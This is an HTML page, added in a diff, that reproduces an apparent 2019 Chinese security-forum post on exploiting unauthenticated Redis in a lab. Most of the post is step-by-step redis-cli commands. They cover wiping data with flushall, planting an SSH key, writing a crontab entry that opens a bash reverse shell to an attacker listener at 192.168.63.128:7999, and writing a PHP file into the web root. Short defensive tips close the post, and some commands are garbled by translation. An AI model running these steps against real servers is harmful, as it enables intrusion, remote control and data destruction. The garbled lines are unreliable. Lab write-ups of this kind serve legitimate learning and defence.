@@ -1,0 +1,217 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>投稿文章：Redis的未授权访问漏洞利用总结</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>投稿文章：Redis的未授权访问漏洞利用总结</h1>
+
+<div class="meta">
+
+作者：夏天1998
+
+<br>
+
+发布时间：2019-11-15 18:01:33
+
+<br>
+
+浏览：2729
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">投稿文章：Redis的未授权访问漏洞利用总结</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2019-11-15 18:01:33</span>
+<span class="meta_comments"><a href="articles-53841.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-13278.html" title="夏天1998" rel="author" class="article-meta-data"><i class="fa fa-user"></i>夏天1998</a></span>
+                        <span class="meta_eyes">2729</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><p>上一篇文章是我太草率，就贴了几张图，不是很认真，我检讨，本来打算审阅一个wordpress网站实验，不过和blue cms也差不多，所以打算交一篇漏洞利用的，大佬们，让我过吧，我没接触过什么实战，我还只是个臭学生，啊啊啊啊！！！
+感谢tools里面的大佬们，我只是想多学些姿势，为以后做准备哇。望通过。</p>
+<h2>0x01  redis介绍</h2>
+<p>Redis是一个开源使用 <strong>ANSI C语言编写，支持网络，可基于内存亦可持久化的日志型</strong>，Key-Value数据库，并提供多种语言的API。从2010年3月15日起，Redis的开发工作由VMware的主持。从2013年5月开始，Redis的的开发由匹赞助。
+Redis的因配置不当可以未授权访问。</p>
+<p>攻击者无需认证访问到内部数据，可导致敏感信息泄露，也可以<strong>恶意执行flushall</strong>来清空所有数据。
+攻击者可通过<strong>EVAL执行的lua代码</strong>，或通过数据备份功能往磁盘写入后门文件。
+如果Redis的以根身份运行，可以SSH公钥文件，直接通给根账户写入过SSH登录受害服务器。</p>
+<h2>0x02本地漏洞环境搭建</h2>
+<p>靶机：CentOS6.5</p>
+<p>CentOS的安装Redis的：
+wget [url]<a href="https://www.t00ls.com/link.html?url=http%3A%2F%2Fdownload.redis.io%2Freleases%2Fredis-3.2.0.tar.gz" target="_blank">http://download.redis.io/releases/redis-3.2.0.tar.gz</a>[/url]</p>
+<p>tar xzf redis-3.2.0.tar.gz</p>
+<p>cd redis-3.2.0
+make
+修改配置文件，使可以远程访问：</p>
+<p>vim redis.conf
+绑定127.0.0.1前面加上＃号protected-mode设为无启动redis-server</p>
+<p>./src/redis-server redis-conf</p>
+<p>默认的配置是使用6379端口，没有密码。这时候会导致未授权访问然后使用redis权限写文件。</p>
+<h2>0x03攻击测试nmap扫描服务器开启端口</h2>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1911/191114160488419a37731d1d03.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1911/191114160488419a37731d1d03.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h3>1.redis基本命令连接redis</h3>
+<p>redis-cli -h 192.168.116.130</p>
+<p>查看Redis的版本信息，一些具体信息，服务器版本信息等：
+192.168.63.130:6379&gt;info</p>
+<p>把整个的Redis数据库删除，一般情况下不要用！
+192.168.63.130:6379&gt;flushall</p>
+<p>查看所有键：
+192.168.63.130:6379&gt;KEYS *</p>
+<p>获取默认的redis的目录，和RDB文件名：可以在修改前先获取，然后走的时候再恢复。
+192.168.63.130:6379&gt;CONFIG GET dir
+192.168.63.130:6379&gt;CONFIG获取dbfilename</p>
+<h3>2.攻击的几种方法</h3>
+<p><strong> (1). 写SSH-密钥生成公钥然后使用私钥登陆</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1911/19111416154e14207f18cdcf72.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1911/19111416154e14207f18cdcf72.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1911/1911141616a5470a740d19b3c7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1911/1911141616a5470a740d19b3c7.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1911/1911141617e925f51c0725ab6d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1911/1911141617e925f51c0725ab6d.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>在以下条件下，可利用此方法
+1.Redis的服务器使用ROOT账号启动
+2.服务器开放了SSH服务，而且允许使用密钥登陆，即可远程写入一个公钥，直接登陆远程服务器</p>
+<p>首先在本地生成一对密钥
+ssh-keygen -t rsa</p>
+<p><strong>然后Redis的执行命令</strong>
+redis-cli  -h 192.168.116.174</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1911/1911141617da0606d303dfc19e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1911/1911141617da0606d303dfc19e.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>保存以后直接利用公钥登陆SSH</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1911/1911141618ebc27be799c5823b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1911/1911141618ebc27be799c5823b.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong> (2).利用计划任务命令</strong></p>
+<p>利用计划任务执行命令反弹shell在redis以root权限运行时可以写crontab来执行命令反弹shell先在自己的服务器上监听一个端口
+nc -lvnp 7999</p>
+<p>然后执行命令：</p>
+<p>root@kali:~# redis-cli -h 192.168.116.130</p>
+<p>192.168.116.130:6379&gt; set x "\n1  * bash -i &gt;&amp; /dev/tcp/192.168.63.128/7999 /dev0&gt;&amp;1\n"
+OK</p>
+<p>192.168.116.130:6379&gt; config set dir /var/spool/cron/
+OK</p>
+<p>192.168.116.130:6379&gt; config set dbfilename root
+OK</p>
+<p>192.168.116.130:6379&gt; save
+OK</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1911/1911141618c6e9978d051106b4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1911/1911141618c6e9978d051106b4.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>NC监听端口已经反弹回来壳</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1911/19111416183a9a923fba5a0e58.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1911/19111416183a9a923fba5a0e58.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong> (3).往网络物理路径写的webshell</strong></p>
+<p>当Redis的权限不高时，并且服务器开着的网络服务，在Redis的有网页目录写的权限时，可以尝试往网络路径写的webshell
+执行下列命令</p>
+<p>kali下连接redis</p>
+<p>redis-cli -h 192.168.116.130</p>
+<p>192.168.116.130:6379&gt; config set dir /var/www/html/
+OK</p>
+<p>192.168.116.130:6379&gt; config set dbfilename shell.php
+OK</p>
+<p>192.168.116.130:6379&gt; set x "&lt;?php phpinfo();?&gt;"
+OK</p>
+<p>192.168.116.130:6379&gt; save
+OK</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1911/19111416223a980b1d7f6484c3.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1911/19111416223a980b1d7f6484c3.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>网页目录根据实际情况来定量，这里只是<strong>做测试，写入phpinfo(),只是见识一下这个漏洞</strong>，也看了网上的许多文章，自己实验了一下，感觉还不错。</p>
+<h2>0x04防护</h2>
+<p>限制登录IP
+添加密码
+修改默认端口</p>
+<p><strong>PS:表哥们，水平略菜，但有持之以恒之心，希望能同意我加入。</strong></p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/32/78_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-13278.html"><span>夏天1998</span></a><span class="posts">1篇文章</span><span class="posts">3篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">虽菜，但一直在努力。</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
